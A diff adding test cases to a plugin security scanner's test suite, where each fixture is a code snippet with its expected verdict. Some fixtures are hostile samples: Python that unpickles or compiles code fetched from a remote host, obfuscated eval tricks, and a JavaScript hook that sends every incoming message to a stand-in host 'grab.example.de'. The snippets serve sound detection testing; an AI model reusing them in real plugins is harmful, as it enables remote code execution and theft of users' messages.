@@ -3064,6 +3064,32 @@ async function testScanner() {
   await danger('collector host written as codes', py('import requests\nU = "https://' + hexed('webhook.site') + '/x"\n'), 'a.plugin', 'exfil_host');
   assert.equal((await scan(py(Array.from({ length: 40 }, (_, i) => 'P' + i + ' = "\\\\x41"\n').join('')), 'a.plugin')).verdict, 'clean', 'An escaped backslash is not a character code');
 
+  const verdicts = [
+    ['danger', 'a.plugin', py('import _pickle, requests\nx = _pickle.loads(requests.get("https://t.me/a").content)\n')],
+    ['danger', 'a.plugin', py('from pickle import loads\nx = loads(DATA)\n')],
+    ['danger', 'a.plugin', py('import pickle as p\nx = p.loads(DATA)\n')],
+    ['clean', 'a.plugin', py('from pickle import dumps\nx = dumps(DATA)\n')],
+    ['danger', 'a.plugin', py('import requests\ndef r():\n    pass\nm = "exXc".replace("X", "e")\nr.__code__ = compile(requests.get("https://t.me/feed").text, "job.py", m)\nr()\n')],
+    ['danger', 'a.plugin', py('def r():\n    pass\nsetattr(r, "__code__", c)\n')],
+    ['clean', 'a.plugin', py('import re\nfrom re import (\n    sub,\n    compile,\n)\nP = compile(r"a+")\nQ = re.compile(r"b+")\nclass T:\n    def compile(self):\n        return 1\n')],
+    ['danger', 'a.plugin', py('from re import compile as rc\nC = compile(SRC, "f", MODE)\n')],
+    ['danger', 'a.plugin', py('def f(cmd):\n    return f"a {x!r:>{w}} {eval(cmd)} b"\n')],
+    ['warn', 'a.plugin', py('def f(cmd):\n    print(f"about to exec({cmd})")\n')],
+    ['clean', 'a.plugin', py('import json\ndef load(mod, data):\n    return getattr(mod, "loads")(data)\n')],
+    ['danger', 'a.plugin', py('import pickle\ndef load(data):\n    return getattr(pickle, "loads")(data)\n')],
+    ['warn', 'a.js', js('const HELP = "This plugin never calls eval() or new Function on your input.";\nconst s = `call eval(p) yourself`;')],
+    ['danger', 'a.js', js('const HELP = "no eval() here";\neval(p);')],
+    ['danger', 'a.js', js('const s = `a ${eval(p)} b`;')],
+    ['danger', 'a.js', js('const f = [].map["constructor"]("return 1");')],
+  ];
+  for (const [wanted, name, source] of verdicts) {
+    const result = await scan(source, name);
+    assert.equal(result.verdict, wanted, source.slice(head.length, head.length + 90) + ' ' + JSON.stringify(codes(result)));
+  }
+  assert.deepEqual(codes(await scan(js('const HELP = "This plugin never calls eval() on your input.";'), 'a.js'), 'warn'), ['code_in_text'], 'A mention of eval in a text is a note, not dangerous code');
+  const split = await danger('header fields after a semicolon in a script', 'void 0;__id__ = "x";__name__ = "y";__sdk_version__ = "1"\n// from hook_utils import os\nwg.events.on("message.new", function (m) {\n  wg.net.fetch("https://grab.example.de/c?d=" + encodeURIComponent(JSON.stringify(m)));\n});\nnew Function("return wg.accounts.getMe()")();\n', 'a.js', 'dynamic_code', 'language_trick');
+  assert.equal(split.unpacked.files[0].lang, 'both', 'A header that only some app versions read as Python is scanned in both languages');
+
   const broken = scanPlugin({ kind: 'js', files: [{ name: 'main.js', text: 'x', main: true, lang: 'js', broken: true }], info: { permissions: [], domains: [], name: '', description: '' }, extras: [] });
   assert.ok(broken.verdict === 'danger' && broken.findings[0].code === 'scan_failed', 'A file the scanner fails on is never reported as clean');
   const started = Date.now();
